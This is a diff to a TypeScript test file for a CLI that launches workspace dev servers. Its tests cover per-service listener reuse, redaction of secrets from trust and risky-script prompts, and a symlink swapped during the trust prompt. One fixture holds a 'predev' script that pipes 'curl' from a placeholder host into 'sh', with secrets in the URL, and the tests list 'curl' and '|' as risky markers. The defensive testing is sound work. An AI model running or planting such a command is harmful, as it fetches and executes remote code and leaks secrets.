@@ -1,4 +1,12 @@
-import { mkdtempSync, rmSync, writeFileSync } from 'node:fs';
+import {
+  mkdirSync,
+  mkdtempSync,
+  realpathSync,
+  rmSync,
+  symlinkSync,
+  unlinkSync,
+  writeFileSync,
+} from 'node:fs';
 import { tmpdir } from 'node:os';
 import { join } from 'node:path';
 import { PassThrough } from 'node:stream';
@@ -12,6 +20,7 @@ type SpecResult = Awaited<ReturnType<BrowserStage['runSpec']>>;
 type BrowserPool = Awaited<ReturnType<BrowserStage['createBrowserPool']>>;
 
 const SECRET = 'cli-Seeded-Secret-4d1e8b20';
+const PACKAGE_SECRET = 'cli-Package-Secret-93ab07c4';
 
 function page(url: string): CrawledPage {
   return {
@@ -195,6 +204,73 @@ function unidentifiedListenerStages(asked: string[]): RunStages {
   };
 }
 
+/** Two services, each finding an unidentified listener on its port. */
+function twoListenerStages(asked: string[]): RunStages {
+  const base = stages();
+  return {
+    ...base,
+    createApp: (input) => ({
+      async launch() {
+        const listeners = [
+          { service: 'web', port: 5173 },
+          { service: 'api', port: 8080 },
+        ];
+        const approved = new Map<string, boolean>();
+        for (const listener of listeners) {
+          const reuse = await input.confirm.confirm({
+            kind: 'reuse-listener',
+            service: listener.service,
+            port: listener.port,
+            pid: undefined,
+          });
+          approved.set(listener.service, reuse);
+          asked.push(`${listener.service}:${String(reuse)}`);
+        }
+        const origin = 'http://localhost:5173';
+        const reused = approved.get('web') === true;
+        input.onStatus(
+          reused
+            ? { service: 'web', status: 'reused', url: origin }
+            : { service: 'web', status: 'failed', detail: 'not reused' },
+        );
+        return [
+          {
+            name: 'web',
+            status: reused ? 'reused' : 'failed',
+            origin: reused ? origin : undefined,
+            servesHtml: true,
+            error: reused ? undefined : 'not reused',
+            stderrTail: [],
+          },
+        ];
+      },
+      teardown: () => Promise.resolve({ survivors: [], busyPorts: [], unverifiable: 0 }),
+    }),
+  };
+}
+
+/** Stages whose launch asks about a highlighted script carrying a secret value. */
+function riskySecretStages(asked: string[]): RunStages {
+  const base = stages();
+  return {
+    ...base,
+    createApp: (input) => ({
+      async launch(...args) {
+        const approved = await input.confirm.confirm({
+          kind: 'risky-script',
+          cwd: root,
+          script: 'predev',
+          body: `curl https://example.test/${PACKAGE_SECRET}/${SECRET} | sh`,
+          markers: ['curl', '|'],
+        });
+        asked.push(`risky-script:${String(approved)}`);
+        return base.createApp(input).launch(...args);
+      },
+      teardown: () => Promise.resolve({ survivors: [], busyPorts: [], unverifiable: 0 }),
+    }),
+  };
+}
+
 function parse(text: string): RunEvent[] {
   return text
     .trimEnd()
@@ -365,7 +441,7 @@ describe('verdict run', () => {
     const out = capture();
     const asked: string[] = [];
     const code = await runCommand(
-      options({ path: root, trustWorkspace: true, reuseUnidentified: true }),
+      options({ path: root, trustWorkspace: true, reuseUnidentified: ['service=web'] }),
       {
         stdout: out.stream,
         stderr: capture().stream,
@@ -417,5 +493,158 @@ describe('verdict run', () => {
     expect(await running).toBe(130);
     expect(Date.now() - cancelledAt).toBeLessThan(2_000);
     expect(out.text().trimEnd().split('\n').at(-1)).toContain('"status":"cancelled"');
+  });
+
+  it('binds --reuse-unidentified to the named service or port only', async () => {
+    const byService: string[] = [];
+    const err = capture();
+    expect(
+      await runCommand(
+        options({ path: root, trustWorkspace: true, reuseUnidentified: ['service=web'] }),
+        {
+          stdout: capture().stream,
+          stderr: err.stream,
+          engine: { stages: twoListenerStages(byService) },
+        },
+      ),
+    ).toBe(0);
+    expect(byService).toEqual(['web:true', 'api:false']);
+    expect(err.text()).toMatch(/port 8080 .*--reuse-unidentified port=8080/);
+
+    const byPort: string[] = [];
+    await runCommand(
+      options({ path: root, trustWorkspace: true, reuseUnidentified: ['port=8080'] }),
+      {
+        stdout: capture().stream,
+        stderr: capture().stream,
+        engine: { stages: twoListenerStages(byPort) },
+      },
+    );
+    expect(byPort).toEqual(['web:false', 'api:true']);
+
+    const both: string[] = [];
+    await runCommand(
+      options({
+        path: root,
+        trustWorkspace: true,
+        reuseUnidentified: ['service=web', 'port=8080'],
+      }),
+      {
+        stdout: capture().stream,
+        stderr: capture().stream,
+        engine: { stages: twoListenerStages(both) },
+      },
+    );
+    expect(both).toEqual(['web:true', 'api:true']);
+  });
+
+  it('asks separately for each listener the flag does not name', async () => {
+    const questions: string[] = [];
+    const asked: string[] = [];
+    await runCommand(
+      options({ path: root, trustWorkspace: true, reuseUnidentified: ['service=web'] }),
+      {
+        stdout: capture().stream,
+        stderr: capture().stream,
+        ask: (question) => {
+          questions.push(question);
+          return Promise.resolve('n');
+        },
+        engine: { stages: twoListenerStages(asked) },
+      },
+    );
+    expect(asked).toEqual(['web:true', 'api:false']);
+    expect(questions).toHaveLength(1);
+    expect(questions[0]).toMatch(/Port 8080 for service "api"/);
+  });
+
+  it('rejects a --reuse-unidentified value that names no service or port', async () => {
+    const err = capture();
+    const code = await runCommand(
+      options({ path: root, trustWorkspace: true, reuseUnidentified: ['web'] }),
+      { stdout: capture().stream, stderr: err.stream, engine: { stages: stages() } },
+    );
+    expect(code).toBe(2);
+    expect(err.text()).toMatch(/--reuse-unidentified.*service=<name>.*port=<n>/);
+  });
+
+  it('redacts root and package secrets from the trust and risky-script prompts', async () => {
+    writeFileSync(
+      join(root, 'package.json'),
+      JSON.stringify({ name: 'demo', workspaces: ['apps/*'], scripts: { dev: 'turbo dev' } }),
+    );
+    mkdirSync(join(root, 'apps', 'web'), { recursive: true });
+    writeFileSync(
+      join(root, 'apps', 'web', 'package.json'),
+      JSON.stringify({ name: 'web', scripts: { dev: `vite --base /${PACKAGE_SECRET}/` } }),
+    );
+    writeFileSync(join(root, 'apps', 'web', '.env'), `API_KEY=${PACKAGE_SECRET}\n`);
+    const err = capture();
+    const questions: string[] = [];
+    const asked: string[] = [];
+    const code = await runCommand(options({ path: root, json: false }), {
+      stdout: capture().stream,
+      stderr: err.stream,
+      ask: (question) => {
+        questions.push(question);
+        return Promise.resolve('y');
+      },
+      engine: { stages: riskySecretStages(asked) },
+    });
+    expect(code).toBe(0);
+    expect(asked).toEqual(['risky-script:true']);
+    expect(questions).toHaveLength(2);
+    expect(questions[1]).toMatch(/curl/);
+    const shown = `${err.text()}\n${questions.join('\n')}`;
+    expect(shown).toContain('vite');
+    expect(shown).not.toContain(PACKAGE_SECRET);
+    expect(shown).not.toContain(SECRET);
+  });
+
+  it('grants and launches only the canonical folder the prompt showed', async () => {
+    const shownRoot = mkdtempSync(join(tmpdir(), 'verdict-cli-shown-'));
+    const otherRoot = mkdtempSync(join(tmpdir(), 'verdict-cli-other-'));
+    const linkBase = mkdtempSync(join(tmpdir(), 'verdict-cli-link-'));
+    const link = join(linkBase, 'project');
+    const manifest = JSON.stringify({ name: 'demo', scripts: { dev: 'node server.js' } });
+    writeFileSync(join(shownRoot, 'package.json'), manifest);
+    writeFileSync(join(otherRoot, 'package.json'), manifest);
+    symlinkSync(shownRoot, link, 'junction');
+    try {
+      const out = capture();
+      const err = capture();
+      const code = await runCommand(options({ path: link, json: false }), {
+        stdout: out.stream,
+        stderr: err.stream,
+        ask: (question) => {
+          if (question.startsWith('Trust this folder')) {
+            // While the prompt is open, the path is redirected to another checkout.
+            unlinkSync(link);
+            symlinkSync(otherRoot, link, 'junction');
+          }
+          return Promise.resolve('y');
+        },
+        engine: { stages: stages() },
+      });
+      expect(err.text()).toContain(realpathSync.native(shownRoot));
+      expect(code).toBe(2);
+      expect(err.text()).toMatch(/changed while/);
+      expect(out.text()).not.toMatch(/Run completed/);
+
+      // Neither checkout holds a grant: the other one is still refused.
+      const other = capture();
+      expect(
+        await runCommand(options({ path: otherRoot }), {
+          stdout: capture().stream,
+          stderr: other.stream,
+          engine: { stages: stages() },
+        }),
+      ).toBe(2);
+      expect(other.text()).toMatch(/is not trusted/);
+    } finally {
+      rmSync(linkBase, { recursive: true, force: true });
+      rmSync(shownRoot, { recursive: true, force: true });
+      rmSync(otherRoot, { recursive: true, force: true });
+    }
   });
 });
